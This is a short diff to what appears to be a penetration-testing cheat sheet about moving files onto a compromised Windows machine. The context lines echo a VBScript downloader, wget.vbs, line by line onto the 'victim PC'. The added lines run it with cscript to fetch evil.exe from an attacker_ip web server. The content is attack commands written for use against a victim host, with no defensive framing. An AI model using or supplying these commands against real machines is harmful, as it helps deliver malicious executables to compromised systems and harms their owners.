@@ -28,3 +28,7 @@ To create wget.ws in victim PC
 * echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1, 1))) >> wget.vbs
 * echo Next >> wget.vbs
 * echo ts.Close >> wget.vbs
+
+## In victim PC
+To run wget.vbs to download file from attacker's web server
+* cscript wget.vbs http://attacker_ip/evil.exe evil.exe
